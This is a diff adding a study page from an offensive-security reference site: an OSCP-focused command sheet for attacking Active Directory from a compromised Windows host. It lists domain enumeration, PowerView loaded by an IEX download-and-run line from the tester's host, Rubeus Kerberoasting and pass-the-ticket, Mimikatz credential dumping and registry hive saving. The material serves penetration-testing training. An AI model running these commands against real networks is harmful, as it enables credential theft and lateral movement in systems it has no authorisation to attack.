@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta content="width=device-width,initial-scale=1" name="viewport"/>
+<title>AD from a Windows foothold: native, PowerView, Rubeus</title>
+<meta content="Enumerate and move from a domain-joined Windows shell: native net/dsquery/adsisearcher, the PowerView cookbook, Rubeus roasting and pass-the-ticket, Mimikatz on owned hosts; gate-ordered, OSCP-legal, each step checked." name="description"/>
+<link href="style.css" rel="stylesheet"/>
+<link href="layout.css" rel="stylesheet"/>
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon"/>
+<link href="study.css" rel="stylesheet"/>
+<link href="task-workflows.css" rel="stylesheet"/>
+
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav aria-label="Main categories" class="site-groups"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" data-open-search="" type="button">Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav aria-label="All pages and shortcuts" class="directory-grid"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a  href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav aria-label="Quick cards pages" class="page-tabs"><a href="quick-cards.html">Choose a task</a><a  href="scripts-card.html">Run or adapt a script</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select disabled="" id="study-mode-select"><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button class="btn" disabled="" id="study-mode-apply" type="button">Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p aria-live="polite" class="study-mode-status" id="study-mode-status" role="status">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" hidden="" id="study-save-actions"><button class="btn" id="study-switch-export" type="button">Export study recovery</button><button class="btn" id="study-switch-continue" type="button">Continue after export</button><button class="btn" id="study-switch-cancel" type="button">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> This card is fully readable. Copy buttons and search need JavaScript; the deep-link anchors and browser Find work without it.</div></noscript>
+<main class="wrap task-page" id="main-content" tabindex="-1" data-study-support="pen200">
+<h1 data-topic-aliases="AD from Windows foothold on-host enumeration living off the land LOLBAS; net user net group net accounts net localgroup dsquery adsisearcher nltest setspn; PowerView Get-DomainUser Get-DomainGroupMember Get-DomainComputer Find-LocalAdminAccess Invoke-ShareFinder Get-NetSession Get-NetLoggedon Find-InterestingDomainAcl Get-DomainObjectAcl Get-DomainTrust; Rubeus kerberoast asreproast tgtdeleg asktgt ptt overpass-the-hash pass-the-key pass-the-ticket; mimikatz sekurlsa logonpasswords ekeys lsadump sam lsa; reg save SAM SYSTEM secretsdump offline; runas netonly winrs Enter-PSSession; whoami groups klist" id="ad-by-hand-from-a-windows-foothold-native-powerview-rubeus-mimikatz">AD by hand, from a Windows foothold — native → PowerView → Rubeus / Mimikatz</h1>
+<p>Start with the <a href="field-ad-methodology.html">AD methodology checklist</a>. This is the Windows-side command companion to the Kali manual. You have a shell on a domain-joined Windows host and want to enumerate
+and move <strong>from that host</strong>, when you cannot or do not want to pivot everything back to NetExec. Three layers,
+in order of what always works: <strong>native</strong> built-ins (no binary to drop) → <strong>PowerView</strong> (one script, read-only)
+→ <strong>Rubeus / Mimikatz</strong> (credential material, on hosts you already own). Every step has a CHECK.</p>
+<p><strong>OSCP boundary (read first).</strong> Enumeration, AS-REP/Kerberoast requests, and dumping credentials on a host
+where you are <em>already</em> admin are standard and allowed. Mimikatz, PowerView, Rubeus and <code>net</code>/<code>dsquery</code> are
+allowed tools. <strong>Not allowed:</strong> forcing authentication to capture hashes (PrintSpooler / PetitPotam / a planted
+<code>.scf</code>/<code>.lnk</code> + Responder = <em>poisoning</em>), NTLM <strong>relay</strong> (<code>ntlmrelayx</code>) and LLMNR/NBNS/mDNS poisoning
+(Responder, mitm6). Spoofing/poisoning is banned; this pack conservatively avoids relay/coercion workflows rather than claiming every possible relay is explicitly banned. Metasploit/Meterpreter: one target only. Re-read the Exam Guide on exam week; a tool name
+is never permission. The Kali manual is <code>field-ad-manual.html</code>; this page is the on-host mirror of it.</p>
+<hr />
+<h2 id="gate-0-who-and-where-am-i">GATE 0 — Who and where am I</h2>
+<pre><button class="copy" type="button">copy</button><code class="language-bat">whoami /all                                  :: SID, group SIDs, and privileges in one view
+whoami /groups &amp; whoami /priv
+echo %USERDOMAIN% %USERNAME% %LOGONSERVER%   :: LOGONSERVER = the DC you authenticated to
+set | findstr /i &quot;domain logonserver&quot;
+klist                                        :: current Kerberos tickets; klist sessions for all logon sessions
+hostname &amp; ipconfig /all | findstr /i &quot;DNS Domain Gateway&quot;
+net localgroup administrators                :: are YOU local admin here? (needed before any dump)
+</code></pre>
+<ul>
+<li><strong>CHECK:</strong> record your SID, the domain, the DC (<code>%LOGONSERVER%</code> without the <code>\\</code>), and whether you are local admin (<code>S-1-5-32-544</code> in <code>whoami /groups</code>, or your name in <code>net localgroup administrators</code>). Local admin here is the entry to GATE 3 dumping.</li>
+</ul>
+<h2 id="gate-1-domain-inventory-with-built-ins-only-no-tool-to-drop">GATE 1 — Domain inventory with built-ins only (no tool to drop)</h2>
+<pre><button class="copy" type="button">copy</button><code class="language-bat">net user /domain                             :: all domain users
+net user &lt;name&gt; /domain                      :: one user: groups, last logon, password age
+net group /domain                            :: all domain groups
+net group &quot;Domain Admins&quot; /domain            :: and &quot;Enterprise Admins&quot;, &quot;Domain Computers&quot;
+net localgroup administrators /domain
+net accounts /domain                         :: password policy and lockout threshold; no setting alone makes guessing safe
+nltest /dclist:%USERDOMAIN%                  :: domain controllers
+nltest /domain_trusts /all_trusts            :: trusts (another domain may be in scope)
+setspn -T %USERDNSDOMAIN% -Q */*             :: every SPN = the Kerberoast target list, no tools needed
+dsquery user -limit 0 &amp; dsquery group        :: only on a DC or with RSAT installed
+</code></pre>
+<p>Pure-PowerShell directory search when <code>dsquery</code>/RSAT is absent (works as any domain user):</p>
+<pre><button class="copy" type="button">copy</button><code class="language-powershell">([adsisearcher]'(objectCategory=user)').FindAll() | % { $_.Properties.samaccountname }
+# Kerberoastable (users with an SPN):
+([adsisearcher]'(&amp;(objectCategory=user)(servicePrincipalName=*))').FindAll() | % { $_.Properties.samaccountname }
+# AS-REP roastable (DONT_REQ_PREAUTH bit set):
+([adsisearcher]'(&amp;(objectCategory=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))').FindAll() | % { $_.Properties.samaccountname }
+# Passwords sitting in descriptions:
+([adsisearcher]'(&amp;(objectCategory=user)(description=*))').FindAll() | % { &quot;$($_.Properties.samaccountname) :: $($_.Properties.description)&quot; }
+</code></pre>
+<ul>
+<li><strong>CHECK:</strong> read the lockout threshold and other controls from <code>net accounts</code> before considering any guessing; a zero/unknown threshold is not a safety guarantee. Record Domain Admins members, the SPN list (Kerberoast), the DONT_REQ_PREAUTH list (AS-REP), and every description — account descriptions often hold cleartext.</li>
+</ul>
+<h2 id="gate-2-powerview-one-script-read-only-much-richer">GATE 2 — PowerView (one script, read-only, much richer)</h2>
+<p>Load it from a share or your HTTP host (hosting and running your own script is OSCP-legal):</p>
+<pre><button class="copy" type="button">copy</button><code class="language-powershell">. .\PowerView.ps1          # or: IEX(New-Object Net.WebClient).DownloadString('http://&lt;kali&gt;/PowerView.ps1')
+Get-Domain ; Get-DomainController ; Get-DomainPolicy
+Get-DomainUser -SPN | select samaccountname               # Kerberoastable
+Get-DomainUser -PreauthNotRequired | select samaccountname # AS-REP roastable
+Get-DomainGroupMember 'Domain Admins' -Recurse | select MemberName
+Get-DomainComputer | select dnshostname,operatingsystem
+Find-LocalAdminAccess                                      # THE lateral map: where your token is local admin
+Get-NetSession -ComputerName &lt;dc&gt; ; Get-NetLoggedon -ComputerName &lt;host&gt;   # where admins are logged in (hunting)
+Invoke-ShareFinder -CheckShareAccess ; Find-InterestingDomainShareFile -Include *.ps1,*.config,*.xml
+Get-DomainTrust ; Get-DomainTrustMapping
+Find-InterestingDomainAcl -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'GenericAll|WriteDacl|WriteOwner|ForceChangePassword|AllExtendedRights' }
+Get-DomainObjectAcl -Identity 'Domain Admins' -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'Generic|Write' }
+</code></pre>
+<ul>
+<li><strong>CHECK:</strong> <code>Find-LocalAdminAccess</code> output is your immediate lateral-movement list. An interesting ACE (GenericAll / WriteDacl / ForceChangePassword / AllExtendedRights) over a user, group or computer is a privilege edge you can abuse <strong>without BloodHound</strong> — see <code>ad.html#nav-dacl-bloodyad</code> for the exact abuse per right. Logged-on admins (Get-NetLoggedon) mark where a hunted credential lives in LSASS.</li>
+</ul>
+<h2 id="gate-3-credential-material-from-the-windows-side">GATE 3 — Credential material from the Windows side</h2>
+<p>Roast from Windows (no Kali needed to <em>request</em>; crack back on Kali):</p>
+<pre><button class="copy" type="button">copy</button><code class="language-powershell">.\Rubeus.exe kerberoast /format:hashcat /outfile:kerb.txt     # service-account TGS hashes
+.\Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt    # pre-auth-disabled AS-REP hashes
+.\Rubeus.exe tgtdeleg                                         # a usable TGT for the current user, no admin needed
+</code></pre>
+<p>Dump <strong>only on hosts where you are already admin</strong> (legitimately compromised):</p>
+<pre><button class="copy" type="button">copy</button><code class="language-text">mimikatz # privilege::debug
+mimikatz # sekurlsa::logonpasswords            # plaintext / NT hashes / Kerberos keys in memory
+mimikatz # sekurlsa::ekeys                     # AES keys for overpass-the-hash / PtK
+mimikatz # lsadump::sam                         # local SAM hashes
+mimikatz # lsadump::lsa /patch                  # LSA secrets (service account passwords, DPAPI)
+</code></pre>
+<p><strong>Practice-lab fallback only unless the exam necessity exception applies.</strong> Saving and transferring registry hives downloads target files; the Exam Guide permits target-to-local downloads only when necessary to compromise the machine, and requires deletion after the objective. Do not run this as a routine collection step. If it is necessary and permitted, verify the target, privilege and cleanup:</p>
+<pre><button class="copy" type="button">copy</button><code class="language-bat">reg save HKLM\SAM  %TEMP%\sam.hiv  &amp; reg save HKLM\SYSTEM %TEMP%\sys.hiv &amp; reg save HKLM\SECURITY %TEMP%\sec.hiv
+:: only if necessary under the exam rule, transfer the files and parse on Kali: impacket-secretsdump -sam sam.hiv -system sys.hiv -security sec.hiv LOCAL
+</code></pre>
+<ul>
+<li><strong>CHECK:</strong> transfer roast hashes to Kali and crack (<code>hashcat -m 13100</code> Kerberoast, <code>-m 18200</code> AS-REP; all modes in the <a href="field-cracking.html">cracking reference</a>). Every secret recovered → associate it with the actual account and store, then test justified assigned host/protocol pairs. Test a member local Administrator secret as a domain account on the DC <strong>only when independent evidence supports that identity association</strong>; a shared username is not enough. Cracking and heavy LSASS work belong on Kali; keep the Windows side to requesting and dumping.</li>
+</ul>
+<h2 id="gate-4-use-a-credential-ticket-from-windows">GATE 4 — Use a credential / ticket from Windows</h2>
+<pre><button class="copy" type="button">copy</button><code class="language-powershell">.\Rubeus.exe asktgt /user:&lt;user&gt; /rc4:&lt;nthash&gt; /ptt     # overpass-the-hash: NT hash -&gt; TGT in memory
+.\Rubeus.exe asktgt /user:&lt;user&gt; /aes256:&lt;key&gt; /ptt     # pass-the-key (AES, stealthier, same result)
+.\Rubeus.exe ptt /ticket:&lt;base64-or-path.kirbi&gt;         # pass-the-ticket: inject an existing ticket
+klist                                                    # CONFIRM the ticket is in the session before using it
+</code></pre>
+<pre><button class="copy" type="button">copy</button><code class="language-bat">runas /netonly /user:%USERDNSDOMAIN%\&lt;user&gt; cmd.exe      :: use a credential for network auth without validating it locally
+winrs -r:&lt;host&gt; cmd.exe                                  :: remote exec over WinRM (or Enter-PSSession &lt;host&gt;)
+</code></pre>
+<ul>
+<li><strong>CHECK:</strong> <code>klist</code> shows the injected/requested ticket, then <code>whoami</code> / a dir of <code>\\&lt;host&gt;\C$</code> from the new context proves the identity works. For proof, open an interactive shell and capture <code>whoami ; ipconfig ; type &lt;proof.txt&gt;</code> in one screenshot.</li>
+</ul>
+<hr />
+<h2 id="windows-only-fallback-from-foothold-to-verified-access">Windows-only fallback — from foothold to verified access</h2>
+<p>Use this sequence when Kali cannot reach the DC or a collector cannot run. It relies on the host's current route and domain context; each failed step has a different explanation.</p>
+<div class="table-wrap"><table class="matrix">
+<thead>
+<tr>
+<th>Step</th>
+<th>Native first</th>
+<th>If it fails</th>
+<th>Confirm</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Identify context</td>
+<td><code>whoami /all</code>, <code>ipconfig /all</code>, <code>echo %LOGONSERVER%</code>, <code>klist</code></td>
+<td>Check the current logon session and DNS suffix; a local token may have no domain reach</td>
+<td>Current identity, DC name, DNS server, ticket cache and route recorded</td>
+</tr>
+<tr>
+<td>Enumerate directory</td>
+<td><code>net user /domain</code>, <code>net group /domain</code>, <code>setspn -T %USERDNSDOMAIN% -Q */*</code></td>
+<td>Use the <code>[adsisearcher]</code> queries in Gate 1; PowerView in Gate 2 only after the script loads cleanly</td>
+<td>Real users/groups/SPNs or the exact error, never an empty-output assumption</td>
+</tr>
+<tr>
+<td>Find an edge</td>
+<td>Read accessible shares and group membership; inspect relevant ACLs</td>
+<td>Use PowerView's <code>Find-LocalAdminAccess</code>, <code>Get-DomainObjectAcl</code> and share functions with the assigned host list</td>
+<td>Edge source, target object, effective right and one justified next test</td>
+</tr>
+<tr>
+<td>Use a new identity</td>
+<td><code>runas /netonly</code> for network credentials, or the ticket commands in Gate 4</td>
+<td>Check <code>klist</code>, DNS/SPN, clock and the service's accepted auth method</td>
+<td>Target accepts the identity; auth and admin are recorded separately</td>
+</tr>
+<tr>
+<td>Reach the next host</td>
+<td><code>winrs</code> or <code>Enter-PSSession</code> only for an assigned host with observed WinRM and rights</td>
+<td>Check WinRM service, network path, remoting policy and the exact error before switching transport</td>
+<td>Remote <code>whoami</code>, target IP, interactive session and required proof path</td>
+</tr>
+</tbody>
+</table></div>
+<p>For a PowerShell remoting session, run <code>whoami; ipconfig</code> <strong>inside the remote session</strong> before reading the objective file. Capture the file contents and target IP in a legible screenshot; a local <code>klist</code>, accepted login or one-shot command is not proof of the required remote access. OffSec's <a href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ">FAQ</a> says a PowerShell session can count as an interactive shell. Record the remote identity and original proof path for the report.</p>
+<h2 id="not-on-this-page-and-why">Not on this page, and why</h2>
+<p>Forced-authentication coercion (PrintSpooler / PetitPotam / a planted <code>.scf</code> or <code>.lnk</code> with Responder), NTLM
+<strong>relay</strong> (<code>ntlmrelayx</code>), and broadcast <strong>poisoning</strong> (Responder, mitm6) are omitted from this exam workflow. Spoofing/poisoning is banned; relay/coercion requires separate feature review and is conservatively avoided here. noPac / sAMAccountName spoofing (CVE-2021-42278/42287) is a CVE
+exploit you may run manually if it breaks no restriction, but it is situational; confirm the current Exam
+Guide before relying on it. Everything on this page stays inside enumeration, standard roasting, and dumping
+on hosts you already own.</p>
+<h2 id="where-this-maps">Where this maps</h2>
+<p>Kali-side equivalent of every step: <code>field-ad-manual.html</code> · the scripts that automate it: <code>field-ad-scripts.html</code>
+· ticket mechanics: <code>kerberos-workflows.html</code> · ACL-edge abuse per right: <code>ad.html#nav-dacl-bloodyad</code> ·
+Mimikatz module detail: <code>mimikatz-reference.html</code> · the gate order and CHECK lines: <code>field-pre-exam-checklist.html</code>.</p>
+
+</main>
+<script src="offline-support.js" defer></script>
+<script src="resilience.js"></script>
+<script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<script src="sitemap.js"></script>
+<script src="study-registry.js"></script>
+<script src="study-core.js"></script>
+<script src="study-modes.js"></script>
+<script src="study-index.js"></script>
+<script src="navigation.js"></script><script src="interface-enhancements.js"></script>
+<script src="study-progress.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="collapse.js"></script>
+<script src="codeface.js"></script>
+</body>
+</html>
